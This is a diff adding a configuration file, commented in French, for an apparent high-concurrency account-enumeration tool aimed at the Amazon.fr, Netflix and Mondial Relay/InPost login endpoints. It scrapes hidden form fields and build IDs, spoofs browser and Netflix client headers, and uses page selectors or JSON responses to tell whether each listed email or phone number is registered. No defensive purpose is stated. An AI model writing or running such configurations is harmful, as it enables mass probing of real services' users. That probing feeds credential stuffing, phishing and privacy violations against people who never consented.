@@ -1,0 +1,71 @@
+[global]
+concurrency = 2000
+timeout_secs = 12
+retry_max = 2
+output_file = "results.json"
+
+[[sites]]
+name = "amazon"
+input_file = "data/amazon.txt"
+# étape 1 : GET pour récupérer les hidden fields OpenID
+preflight_url = "https://www.amazon.fr/ap/signin?openid.return_to=https%3A%2F%2Fwww.amazon.fr%2F&openid.identity=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.assoc_handle=frflex&openid.mode=checkid_setup&openid.claimed_id=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0%2Fidentifier_select&openid.ns=http%3A%2F%2Fspecs.openid.net%2Fauth%2F2.0"
+submit_url    = "https://www.amazon.fr/ap/signin"
+method        = "POST_FORM"
+form_field    = "email"
+# champs hidden à extraire du preflight et reinjecter
+hidden_fields = ["appActionToken", "appAction", "openid.return_to", "prevRID", "workflowState", "openid.identity", "openid.assoc_handle", "openid.mode", "openid.claimed_id", "openid.ns", "pageId", "showPasswordChecked"]
+# si le numéro existe → amazon redirige vers page password (input#ap_password présent)
+success_selector = "input#ap_password"
+# si inexistant → erreur dans ce div
+failure_selector = "#auth-error-message-id"
+headers = [
+  ["User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36"],
+  ["Accept-Language", "fr-FR,fr;q=0.9"],
+  ["Origin", "https://www.amazon.fr"],
+  ["Referer", "https://www.amazon.fr/ap/signin"],
+]
+
+[[sites]]
+name = "netflix"
+input_file = "data/netflix.txt"
+# preflight : GET login pour extraire le serverState/authURL et les cookies
+preflight_url = "https://www.netflix.com/fr/login"
+# Netflix appelle son API shakti — l'URL contient un buildId dynamique extrait du preflight
+submit_url    = "https://www.netflix.com/api/shakti/DYNAMIC/login"
+method        = "POST_JSON"
+form_field    = "userLoginId"
+# champs à extraire du HTML du preflight (balise script JSON embarquée)
+extract_build_id = true
+# réponse JSON : errorCode absent ou vide = found
+json_success_absent_key = "errorCode"
+# codes d'erreur connus = not_found
+json_error_codes = ["P-NF4005", "P-NF4011", "incorrect_password"]
+headers = [
+  ["User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36"],
+  ["Accept", "application/json"],
+  ["Content-Type", "application/json"],
+  ["X-Netflix.browserName", "Chrome"],
+  ["X-Netflix.browserVersion", "124"],
+  ["X-Netflix.clientType", "akira"],
+  ["X-Netflix.esnPrefix", "NFCDCH-02-"],
+  ["Referer", "https://www.netflix.com/fr/login"],
+  ["Origin", "https://www.netflix.com"],
+]
+
+[[sites]]
+name = "mondial_relay"
+input_file = "data/mondial_relay.txt"
+preflight_url = "https://account.inpost-group.com/auth?lang=fr&brand=mr&client_id=inpost-web-consumer-umbraco&nrc=1"
+submit_url    = "https://account.inpost-group.com/api/v1/users/check-existence"
+method        = "POST_JSON"
+form_field    = "login"
+# réponse : {"exists": true} ou {"exists": false}
+json_success_key   = "exists"
+json_success_value = "true"
+headers = [
+  ["User-Agent", "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 Chrome/124.0 Safari/537.36"],
+  ["Accept", "application/json"],
+  ["Content-Type", "application/json"],
+  ["Referer", "https://account.inpost-group.com/"],
+  ["Origin", "https://account.inpost-group.com"],
+]
